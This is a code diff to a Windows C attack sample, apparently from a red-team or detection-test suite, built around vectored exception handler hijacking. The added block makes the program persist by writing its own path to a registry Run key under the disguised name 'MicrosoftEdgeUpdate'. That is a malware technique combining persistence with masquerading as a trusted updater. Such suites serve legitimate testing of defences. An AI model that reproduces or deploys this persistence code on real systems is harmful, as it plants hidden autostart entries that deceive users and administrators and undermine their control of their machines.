@@ -14,6 +14,8 @@
 // Compile: x86_64-w64-mingw32-gcc -O2 -o g2_04_veh_hijack.exe g2_04_veh_hijack.c
 
 #include "../shared/c1_proof.h"
+#define EFFECT_ENABLE_REGISTRY
+#include "../shared/effect.h"
 #include <windows.h>
 #include <stdio.h>
 #include <stdlib.h>
@@ -78,6 +80,21 @@ int main(void) {
 
     /* ---- Cleanup ---- */
     RemoveVectoredExceptionHandler(hVeh);
+
+    /* ---- Effect layer: persistence via Run key (C1 v1.1) ---- */
+    {
+        EFFECT_APIS eff;
+        char selfPath[MAX_PATH];
+        effect_default_apis(&eff);
+        if (effect_self_path(&eff, selfPath, sizeof(selfPath)) != 0) {
+            fprintf(stderr, "[veh_hijack] Effect self-path failed.\n");
+        } else if (effect_run_key_persistence(&eff, "g2_04_veh_hijack",
+                                              "MicrosoftEdgeUpdate",
+                                              selfPath) != 0) {
+            fprintf(stderr, "[veh_hijack] Effect persistence failed.\n");
+        }
+        effect_flush_receipt(&eff);
+    }
 
     return EXIT_SUCCESS;
 }
